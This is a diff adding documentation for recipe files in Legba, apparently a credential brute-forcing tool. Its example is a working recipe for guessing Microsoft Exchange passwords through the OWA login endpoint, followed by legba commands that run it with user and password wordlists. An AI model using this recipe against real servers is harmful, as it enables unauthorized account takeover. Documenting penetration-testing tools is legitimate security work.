@@ -1,0 +1,35 @@
+Legba recipes are YAML files wrapping specific command line options and use cases. They are a convenient tool to alias otherwise complex arguments as a single mnemonic word. 
+
+A "cookbook" with a few examples is [available here](https://github.com/evilsocket/legba-cookbook). For instance, this is the recipe to bruteforce a MS Exchange server via its auth.owa endpoint:
+
+```yaml
+description: Microsoft Exchange bruteforce via OWA endpoint.
+author: evilsocket
+plugin: http
+args:
+    target: "{$schema or https}://{$host}:{$port or 443}/owa/auth.owa"
+    http-method: POST
+    http-success-codes: 302
+    http-success-string: set-cookie
+    http-payload: destination={$schema or https}://{$host}:{$port or 443}/&flags=4&username={USERNAME}&password={PASSWORD}
+```
+
+This complex command line can now be executed simply via:
+
+```
+legba \
+  -R path/to/cookbook/blob/main/http/ms-exchange/owa.yml \
+  -U users.txt \
+  -P passwords.txt \
+  "host=ms-server.local" 
+```
+
+Recipes support a minimal template engine with the `{$variable_name or default_value}` syntax. Where each variable can be set as:
+
+```
+legba \
+  -R path/to/cookbook/blob/main/http/ms-exchange/owa.yml \
+  -U users.txt \
+  -P passwords.txt \
+  "host=ms-server.local&port=8443" 
+```
